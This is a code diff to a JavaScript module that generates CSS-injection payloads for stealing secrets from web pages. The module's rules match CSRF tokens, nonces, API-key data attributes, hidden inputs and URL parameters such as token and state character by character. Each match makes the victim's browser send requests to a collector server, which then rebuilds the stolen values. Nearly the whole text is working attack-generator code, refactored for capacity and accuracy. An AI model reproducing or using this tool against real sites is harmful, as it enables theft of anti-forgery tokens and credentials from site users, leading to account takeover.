@@ -22,23 +22,23 @@
 //      every URL namespaced by field so the server can tell fields apart
 //      (identical URLs from different elements only load once):
 //
-//        GET /0/abcd       field 0's value contains "abcd"
-//        GET /0/s/ab       field 0's value starts with "ab"
-//        GET /0/e/ab       field 0's value ends with "ab" (URL params: one
-//                          of several candidate ends)
+//        GET /0/abc        field 0's value contains "abc" (non-hex: "aB")
+//        GET /0/g/2x       ...at least one of the longer windows in group 2x
+//        GET /0/s/0a       field 0's value starts with "a"; 1b: then "b"
+//        GET /0/e/0a       field 0's last char but one is "a"; 1b: the last "b"
+//        GET /0/t/ab       (URL params) a value may end with "ab", one of
+//                          several candidate ends
 //        GET /0/r/ab       (URL params) some param value starts with "ab"
-//        GET /0/c/aB       (non-hex charsets) field 0's value contains "aB",
-//                          case-sensitively; the windows above are then
-//                          case-insensitive (see public/payload.js)
+//
+//      See public/payload.js for the windows and groups.
 //
 // Rules are built as data ({ scope, match, prop, path }) and rendered to CSS
 // separately, so tests can evaluate exactly the rules the CSS is made from.
 (function (root) {
   const P = typeof module !== 'undefined' && module.exports ? require('./payload') : root;
   const {
-    ANCHOR_LENGTH, MAX_LAYERS_PER_BOX, PSEUDO_BOXES, shortName, allWindows,
-    attributeTest, collectorURL, backgroundList, charsetOf, windowSizeFor, caseBigrams, caseBigramCount,
-    pathChunk,
+    ANCHOR_LENGTH, MAX_LAYERS_PER_BOX, PSEUDO_BOXES, shortName, allWindows, attributeTest, anyOf,
+    collectorURL, backgroundList, pathChunk, probePlan, windowProbes, anchorProbes,
   } = P;
 
   // --- wordlists ---------------------------------------------------------------
@@ -160,9 +160,10 @@
   // --- matches and rules -------------------------------------------------------
 
   // A match tests one element:
-  //   { tag, attrs: [test], is: [test], not: [test] }
+  //   { tag, attrs: [test], is: [test], any: [test], not: [test] }
   // where test = [name] (present) or [name, op, value, caseInsensitive].
-  // `is` passes if any of its tests pass, `not` fails if any of its tests pass.
+  // `is` and `any` each pass if any of their tests pass (`is` picks the element,
+  // `any` tests its value), `not` fails if any of its tests pass.
 
   function renderTest([name, op, value, ci]) {
     if (!op) return `[${name}]`;
@@ -178,6 +179,7 @@
     const tag = m.tag || '';
     let tests = '';
     for (const t of m.attrs || []) tests += renderTest(t);
+    if (m.any) tests += anyOf(m.any.map(renderTest));
     const list = m.is && m.is.length ? m.is.map(renderTest).join(',') : '';
     const not = m.not && m.not.length ? `:not(${m.not.map(renderTest).join(',')})` : '';
     if (wrap && list && !tests && !not) return `${tag}:is(${list})`;
@@ -292,10 +294,6 @@
   const ONE_SHOT_META_NAMES = ['csrf-token', 'csrf', 'token', 'nonce'];
   const ONE_SHOT_URL_NAMES = ['token', 'code', 'state', 'key', 'csrf'];
   const ONE_SHOT_DATA_NAMES = ['data-csrf-token', 'data-token', 'data-api-key', 'data-nonce', 'data-key'];
-  // The union of supported non-hex alphabets. One probe set covers all whole
-  // values; recon selects the narrower alphabet for reconstruction afterward.
-  const ONE_SHOT_CHARSET = { fold: '0123456789abcdefghijklmnopqrstuvwxyz+/=-_', cased: true, windows: [3] };
-
   function reconPayload(cfg = {}) {
     const targets = new Set(cfg.targets || TARGETS);
     const rules = [];
@@ -447,8 +445,7 @@
   }
 
   // Each kind of host is one element (plus its ::before/::after), so it can
-  // only carry so many layers: one 4-char hex field or one non-hex field, or
-  // ~16 3-char hex fields.
+  // only carry so many layers: about 9 4-char hex fields or 6 non-hex ones.
   const HOST_CAPACITY = MAX_LAYERS_PER_BOX * (1 + PSEUDO_BOXES.length);
   const WHOLE_KINDS = new Set(['input', 'meta', 'data']);
   // Hosts each kind can fall back to when its preferred one is full: any
@@ -456,13 +453,11 @@
   const FALLBACK_HOSTS = { input: ['form', 'html'], data: ['self', 'html'] };
 
   function layersFor(field) {
-    const cs = charsetOf(field.charset);
-    const k = windowSizeFor(field.charset, field.windowSize);
-    const anchors = cs.fold.length ** ANCHOR_LENGTH;
-    // start + windows + case pairs + end, and for URL params the per-value
-    // "&" ends, the "#" end and the run starts.
-    return cs.fold.length ** k + caseBigramCount(cs) + 2 +
-      (WHOLE_KINDS.has(field.kind) ? 0 : 2 * anchors + 1);
+    const { cs, base, levels } = probePlan(field);
+    // Windows, groups, and the start and end chars; or for URL params the start
+    // chars, the "&", "#" and final ends, and the run starts.
+    return base.alphabet.length ** base.k + levels.reduce((n, l) => n + l.groups, 0) +
+      (WHOLE_KINDS.has(field.kind) ? 2 * ANCHOR_LENGTH : ANCHOR_LENGTH + 2 * cs.fold.length ** ANCHOR_LENGTH + 2);
   }
 
   function hostKey(field) {
@@ -484,8 +479,8 @@
       const host = options.find(h => (used.get(hostKey({ ...field, host: h })) || 0) + need <= HOST_CAPACITY);
       if (!host) {
         return {
-          error: `no room for ${field.name}: each kind of element can carry one 4-char hex or ` +
-            'non-hex field (or ~16 3-char hex ones). Use 3-char hex windows or extract it in a separate pass.',
+          error: `no room for ${field.name}: this kind of element is already carrying as many fields as it can. ` +
+            'Extract it in a separate pass.',
         };
       }
       const key = hostKey({ ...field, host });
@@ -495,7 +490,7 @@
     return { fields: out };
   }
 
-  // Each field: { id, kind, name, host, windowSize, charset }. Field ids namespace the
+  // Each field: { id, kind, name, host, windowSize, charset, exact }. Field ids namespace the
   // URLs; the props share one counter so fields never clash. Rules retain full
   // matches for evaluation; group/test also express them as nested CSS.
   //
@@ -511,9 +506,9 @@
     let displayMeta = false;
     for (const field of fields) {
       const { match, attr, whole } = fieldTarget(field);
-      const cs = field.charset === 'auto' ? ONE_SHOT_CHARSET : charsetOf(field.charset);
-      const k = field.charset === 'auto' ? 3 : windowSizeFor(field.charset, field.windowSize);
-      // Non-hex windows and anchors are case-insensitive; case pairs aren't.
+      const plan = probePlan(field);
+      const { cs } = plan;
+      // Anchors are always matched case-insensitively.
       const ci = cs.cased;
       const scope = field.host === 'form' || field.host === 'html' ? field.host : 'self';
       const id = field.id;
@@ -521,46 +516,38 @@
       if (key === 'data') dataNames.push(...(field.names || [field.name]));
       if (!shared.has(key)) shared.set(key, new Set());
       const props = shared.get(key);
-      const rule = (test, prop, path) => {
-        const tests = attr ? { attrs: [test] } : { is: field.names.map(name => [name, test[1], test[2], test[3]]) };
-        const fullMatch = attr ? withTests(match, tests) : tests;
-        rules.push({ scope, match: fullMatch, group: match,
-          test: tests, prop, path: `${id}/${path}` });
+      // `tests` are for the field's attribute; `whole` data fields may be any of
+      // several attributes, each of which needs its own.
+      const rule = (tests, prop, path) => {
+        const any = tests.flatMap(([op, value, caseless]) =>
+          (attr ? [attr] : field.names).map(name => [name, op, value, caseless]));
+        rules.push({ scope, match: { ...match, any }, group: match, test: { any }, prop, path: `${id}/${path}` });
         props.add(prop);
       };
+      // The start of a URL param: every way it can be written.
+      const paramStart = c => (field.names || [field.name]).flatMap(name =>
+        [...'?&'].map(sep => ['*=', `${sep}${name}=${c}`, true]));
 
-      const anchors = allWindows(cs.fold, ANCHOR_LENGTH);
-      for (const a of anchors) {
-        if (whole) rule([attr, '^=', a, ci], `s${id}-`, 's/' + pathChunk(a));
-        else {
-          // Both separators set the same property and URL at the same
-          // specificity, so one :is() retains both probes and their order.
-          const test = { is: (field.names || [field.name]).flatMap(name =>
-            [...'?&'].map(sep => [attr, '*=', `${sep}${name}=${a}`, true])) };
-          rules.push({ scope, match: { tag: match.tag, ...test }, group: match,
-            test, prop: `s${id}-`, path: `${id}/s/${pathChunk(a)}` });
-          props.add(`s${id}-`);
-        }
-      }
-      for (const w of allWindows(cs.fold, k)) rule([attr, '*=', w, ci], shortName(n++), pathChunk(w));
-      for (const p of caseBigrams(cs)) rule([attr, '*=', p], shortName(n++), 'c/' + pathChunk(p));
-      for (let i = 0; i < anchors.length; i++) {
-        const a = anchors[i];
-        const path = pathChunk(a);
-        rule([attr, '$=', a, ci], `e${id}-`, 'e/' + path);
-        // A URL param usually ends at the next "&" (or "#"), but other params
-        // end there too, so each candidate end gets its own property and they
-        // all reach the server rather than only the last matching rule.
-        if (!whole) {
+      const anchors = anchorProbes(cs, 's', c => (whole ? [['^=', c, ci]] : paramStart(c)));
+      if (whole) anchors.push(...anchorProbes(cs, 'e', c => [['$=', c, ci]]));
+      for (const { tests, at, path } of anchors) rule(tests, `${at}_${id}-`, path);
+      for (const { tests, path } of windowProbes(plan)) rule(tests, shortName(n++), path);
+      if (!whole) {
+        allWindows(cs.fold, ANCHOR_LENGTH).forEach((a, i) => {
+          const path = pathChunk(a);
+          rule([['$=', a, ci]], `e${id}-`, `t/${path}`);
+          // A URL param usually ends at the next "&" (or "#"), but other params
+          // end there too, so each candidate end gets its own property and they
+          // all reach the server rather than only the last matching rule.
           // Base64's "+/=" cannot appear in property names; use the anchor's
           // index with a trailing "_", which base64 itself never contains.
           const prop = /^[\w-]+$/.test(a) ? a : i.toString(36) + '_';
-          rule([attr, '*=', a + '&', ci], `e${id}-${prop}`, 'e/' + path);
-          rule([attr, '*=', a + '#', ci], `f${id}-`, 'e/' + path);
+          rule([['*=', a + '&', ci]], `e${id}-${prop}`, `t/${path}`);
+          rule([['*=', a + '#', ci]], `f${id}-`, `t/${path}`);
           // Where every param value starts, so the solver can tell whole junk
           // params from a token spliced into one.
-          rule([attr, '*=', '=' + a, ci], `r${id}-${prop}`, 'r/' + path);
-        }
+          rule([['*=', '=' + a, ci]], `r${id}-${prop}`, `r/${path}`);
+        });
       }
       if (field.kind === 'meta') displayMeta = true;
     }
@@ -593,17 +580,18 @@
     const targets = new Set(cfg.targets || TARGETS);
     const dataNames = (cfg.dataNames || ONE_SHOT_DATA_NAMES).filter(n => DATA_ATTRS.includes(n));
     const urlCharset = ['hex', 'alnum', 'base64', 'base64url'].includes(cfg.urlCharset) ? cfg.urlCharset : 'hex';
-    const urlWindow = windowSizeFor(urlCharset, cfg.urlWindow);
+    const urlWindow = P.windowSizeFor(urlCharset, cfg.urlWindow);
+    const urlExact = cfg.urlExact === true;
     const fields = [];
-    const add = (kind, names, charset, windowSize, host) => {
-      if (names.length) fields.push({ id: firstId + fields.length, kind, names, charset, windowSize, host });
+    const add = (kind, names, charset, windowSize, host, exact = false) => {
+      if (names.length) fields.push({ id: firstId + fields.length, kind, names, charset, windowSize, host, exact });
     };
     if (targets.has('input')) add('input', cfg.inputNames || ONE_SHOT_INPUT_NAMES, 'auto', 3, 'html');
     if (targets.has('meta')) add('meta', cfg.metaNames || ONE_SHOT_META_NAMES, 'auto', 3, 'self');
     if (targets.has('url')) {
       const urlKinds = cfg.urlKinds || ['a'];
-      if (urlKinds.includes('a')) add('a', cfg.urlNames || ONE_SHOT_URL_NAMES, urlCharset, urlWindow, 'self');
-      if (urlKinds.includes('form')) add('form', cfg.urlNames || ONE_SHOT_URL_NAMES, urlCharset, urlWindow, 'self');
+      if (urlKinds.includes('a')) add('a', cfg.urlNames || ONE_SHOT_URL_NAMES, urlCharset, urlWindow, 'self', urlExact);
+      if (urlKinds.includes('form')) add('form', cfg.urlNames || ONE_SHOT_URL_NAMES, urlCharset, urlWindow, 'self', urlExact);
     }
     if (targets.has('data')) add('data', dataNames, 'auto', 3, 'self');
     return fields;
@@ -634,7 +622,7 @@
   const api = {
     INPUT_NAMES, META_NAMES, URL_PARAMS, DATA_ATTRS, RECON_KINDS, FIELD_KINDS, TARGETS,
     ONE_SHOT_INPUT_NAMES, ONE_SHOT_META_NAMES, ONE_SHOT_URL_NAMES, ONE_SHOT_DATA_NAMES,
-    ONE_SHOT_CHARSET, oneShotFields, oneShotPayload, generateOneShotCSS,
+    oneShotFields, oneShotPayload, generateOneShotCSS,
     renderMatch, render, reconPayload, generateReconCSS, fieldsFromRecon,
     fieldTarget, assignHosts, extractPayload, generateBlindCSS,
   };
